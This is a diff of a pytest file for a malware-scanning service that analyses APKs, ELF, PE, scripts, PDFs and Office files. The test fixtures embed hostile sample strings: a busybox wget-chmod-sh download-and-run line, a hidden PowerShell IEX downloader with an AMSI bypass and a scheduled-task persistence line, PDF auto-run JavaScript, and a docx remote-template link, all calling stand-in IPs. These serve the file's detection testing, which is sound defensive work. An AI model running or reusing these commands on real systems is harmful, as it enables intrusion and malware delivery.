@@ -39,13 +39,21 @@ def fake_google(monkeypatch, listings=None, search_results=None, calls=None):
 
 
 # ---------------------------------------------------------------- Test F: invalid APK
-def test_F_invalid_apk_rejected(client, apks):
-    r = upload(client, apks["text"], google=False)
-    assert r.status_code == 400 and "not a ZIP/APK" in r.json()["detail"]
+def test_F_invalid_apk_analysed_as_what_it_is(client, apks):
+    """Brief update: non-APK input is no longer rejected; it is analysed with the generic file engine,
+    labelled as what it really is, and never sent to Google Play."""
+    r = upload(client, apks["text"], google=True)
+    assert r.status_code == 202, r.text
+    body = wait(client, r.json()["analysis_id"])
+    assert body["status"] == "completed" and body["app"]["artifact"] == "text"
+    assert "not an Android package" in body["input_note"]
+    assert body["mode_label"] == "File Security Analysis" and body["google_verification_enabled"] is False
+    assert body["google_play"]["status"] == "skipped" and "Not applicable" in body["google_play"]["message"]
     r = upload(client, apks["zip_no_manifest"], google=False)
-    assert r.status_code == 400 and "AndroidManifest.xml" in r.json()["detail"]
-    r = client.post("/api/analyze", files={"file": ("notes.txt", b"hello", "text/plain")}, data={"google_verification": "false"})
-    assert r.status_code == 400
+    body = wait(client, r.json()["analysis_id"])
+    assert body["app"]["artifact"] == "archive" and "AndroidManifest.xml" in body["input_note"]
+    r = client.post("/api/analyze", files={"file": ("empty.txt", b"", "text/plain")}, data={"google_verification": "false"})
+    assert r.status_code == 400 and "empty" in r.json()["detail"]
 
 
 # ---------------------------------------------------------------- Test A: Google OFF
@@ -359,10 +367,12 @@ def test_zip_and_bundle_inputs(client, apks):
     assert body["input_kind"] == "bundle" and "base.apk" in body["input_note"]
     assert body["app"]["package_name"] == "com.cudacartel.demo.notes"
     # zip with no APK, and .aab
-    r = client.post("/api/analyze", files={"file": ("x.zip", _zip_bytes({"a.txt": b"x"}), "application/zip")}, data={"google_verification": "false"})
-    assert r.status_code == 400 and "No Android APK" in r.json()["detail"]
+    r = client.post("/api/analyze", files={"file": ("x.zip", _zip_bytes({"a.txt": b"hello world text"}), "application/zip")}, data={"google_verification": "false"})
+    body = wait(client, r.json()["analysis_id"])
+    assert body["app"]["artifact"] == "text" and "no Android app inside" in body["input_note"]
     r = client.post("/api/analyze", files={"file": ("x.aab", _zip_bytes({"base/manifest/AndroidManifest.xml": b"x"}), "application/octet-stream")}, data={"google_verification": "false"})
-    assert r.status_code == 400 and "bundletool" in r.json()["detail"]
+    body = wait(client, r.json()["analysis_id"])
+    assert body["app"]["artifact"] == "archive" and "bundletool" in body["input_note"]
 
 
 def test_pdf_report_download(client, apks):
@@ -403,5 +413,111 @@ def test_malwarebazaar_style_encrypted_zips(client, apks):
     r = post("sample.zip", _aes_zip({"x.apk": benign}, b"s3cret"))
     assert r.status_code == 400 and "password" in r.json()["detail"]
     # encrypted ELF (not an Android app) -> says what it is
-    r = post("elf.zip", _aes_zip({"deadbeef.elf": b"\x7fELF" + b"\0" * 60}, b"infected"))
-    assert r.status_code == 400 and "ELF" in r.json()["detail"] and "deadbeef.elf" in r.json()["detail"]
+    r = post("elf.zip", _aes_zip({"deadbeef.elf": _tiny_elf(b"/bin/busybox wget http://198.51.100.7/x; chmod 777 x; /dev/watchdog xc3511")}, b"infected"))
+    assert r.status_code == 202, r.text
+    body = wait(client, r.json()["analysis_id"])
+    assert body["app"]["artifact"] == "elf" and "deadbeef.elf" in body["input_note"]
+
+
+
+def _tiny_elf(payload: bytes) -> bytes:
+    """Structurally valid 64-bit x86-64 ELF: header + one RWX PT_LOAD segment, no section table (like packed IoT malware)."""
+    import struct
+    ehdr = struct.pack("<4sBBBBB7xHHIQQQIHHHHHH", b"\x7fELF", 2, 1, 1, 0, 0, 2, 62, 1, 0x400078, 64, 0, 0, 64, 56, 1, 0, 0, 0)
+    body = b"\x90" * 8 + payload
+    total = 64 + 56 + len(body)
+    phdr = struct.pack("<IIQQQQQQ", 1, 7, 0, 0x400000, 0x400000, total, total, 0x1000)
+    return ehdr + phdr + body
+
+
+def _post_file(client, name, data, google=False):
+    r = client.post("/api/analyze", files={"file": (name, data, "application/octet-stream")}, data={"google_verification": str(google).lower()})
+    assert r.status_code == 202, r.text
+    return wait(client, r.json()["analysis_id"])
+
+
+def _titles(body):
+    return {f["title"] for f in body["static_analysis"]["findings"]}
+
+
+def test_elf_iot_bot(client):
+    body = _post_file(client, "bot.elf", _tiny_elf(b"/bin/busybox ECCHI\0/dev/watchdog\0xc3511\0vizxv\0udp flood\0wget http://198.51.100.7/bins.sh; chmod 777 bins.sh; sh bins.sh\0"))
+    t = _titles(body)
+    assert body["app"]["artifact"] == "elf" and body["static_analysis"]["file_details"]["format"].startswith("ELF")
+    assert {"IoT botnet indicators (Mirai-like)", "Denial-of-service attack functions", "Downloads and runs other files",
+            "Writable and executable memory segment", "Section headers removed", "Botnet profile"} <= t
+    assert body["risk_assessment"]["category"] == "High Risk"
+    assert body["google_play"]["status"] == "skipped" and body["report"]["non_technical"]["headline"]
+    assert any(r[0] == "Architecture" for r in body["static_analysis"]["file_details"]["summary"])
+
+
+def test_pe_parsed_and_disguise(client):
+    import sys
+    exe = open(sys.executable, "rb").read()
+    body = _post_file(client, "python.exe", exe)
+    assert body["app"]["artifact"] in ("pe", "elf", "macho")
+    assert body["static_analysis"]["file_details"]["tables"]
+    # same binary disguised as a PDF -> mismatch finding
+    body = _post_file(client, "invoice.pdf", exe)
+    assert "File type does not match its extension" in _titles(body)
+
+
+def test_script_pdf_office(client):
+    ps = (b"powershell -nop -w hidden -ep bypass -c \"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a.ps1')\"\n"
+          b"[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')\nschtasks /create /tn u /tr x.exe\n")
+    body = _post_file(client, "update.ps1", ps)
+    assert body["app"]["artifact"] == "script" and body["risk_assessment"]["category"] == "High Risk"
+    assert {"Antimalware (AMSI) bypass", "Downloads and runs other files", "Downloader that also evades security"} <= _titles(body)
+
+    pdf = b"%PDF-1.7\n1 0 obj << /Type /Catalog /OpenAction 2 0 R >> endobj\n2 0 obj << /S /JavaScript /JS (app.alert(1)) >> endobj\ntrailer << /Root 1 0 R >>\n%%EOF"
+    body = _post_file(client, "doc.pdf", pdf)
+    assert body["app"]["artifact"] == "pdf" and "JavaScript that runs automatically when opened" in _titles(body)
+
+    rels = ('<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+            '<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" '
+            'Target="http://198.51.100.20/t.dotm" TargetMode="External"/></Relationships>')
+    docx = _zip_bytes({"[Content_Types].xml": b"<Types/>", "word/document.xml": b"<w:document/>", "word/_rels/settings.xml.rels": rels.encode()})
+    body = _post_file(client, "report.docx", docx)
+    assert body["app"]["artifact"] == "office" and "Loads a remote template or object when opened" in _titles(body)
+
+
+def test_generic_pdf_report(client):
+    body = _post_file(client, "bot.elf", _tiny_elf(b"/dev/watchdog xc3511 udp flood"))
+    pdf = client.get(f"/api/report/{body['analysis_id']}/pdf")
+    assert pdf.status_code == 200 and pdf.content[:5] == b"%PDF-"
+
+
+def test_samples_never_written_to_disk(client):
+    """Archive contents and non-APK uploads are analysed in memory: nothing appears under data/jobs."""
+    from app.config import settings
+    jobs = settings.data_dir / "jobs"
+    before = set(jobs.rglob("*")) if jobs.exists() else set()
+    body = _post_file(client, "sample.zip", _aes_zip({"x.elf": _tiny_elf(b"/dev/watchdog xc3511 udp flood")}, b"infected"))
+    assert body["app"]["artifact"] == "elf"
+    _post_file(client, "raw.bin", _tiny_elf(b"/dev/watchdog"))
+    after = set(jobs.rglob("*")) if jobs.exists() else set()
+    assert after == before
+
+
+def test_iot_loader_stub_and_av_escalation():
+    """Mirai-style 'dlr' stub (raw 'GET /mips HTTP/1.0') is recognised statically, and an exact-hash VirusTotal
+    match flagged by >= 10 engines escalates to High Risk (with the family recorded as its own finding)."""
+    import hashlib
+    from app import filescan, risk
+    from app.schemas import DynamicAnalysis, Finding
+    data = _tiny_elf(b"GET /mips HTTP/1.0\r\n\r\n")
+    h = {"sha256": hashlib.sha256(data).hexdigest(), "sha1": "", "md5": "", "size": len(data)}
+    _app, st = filescan.analyse(data, "x.elf", h)
+    titles = {f.title for f in st.findings}
+    assert {"Builds its own HTTP download request", "Fetches CPU-specific payloads (IoT botnet loader pattern)",
+            "Tiny self-contained downloader stub", "Botnet profile"} <= titles
+    offline = risk.evaluate(st, None, None, False)
+    assert offline.category == "Suspicious"
+    dyn = DynamicAnalysis(status="completed", provider="VirusTotal", score=3.8, av_malicious=12, av_total=63, findings=[
+        Finding(evidence_id="DYN-001", type="dynamic", severity="critical", title="Antivirus reputation: 12/63", description="",
+                source="virustotal", capability="dyn:av_reputation", weight=21.2)])
+    online = risk.evaluate(st, dyn, None, False)
+    assert online.category == "High Risk" and any("12/63 antivirus engines" in r for r in online.rationale)
+    few = dyn.model_copy(update={"av_malicious": 3, "findings": []})
+    clean_st = st.model_copy(update={"findings": []})
+    assert risk.evaluate(clean_st, few, None, False).category == "Suspicious"
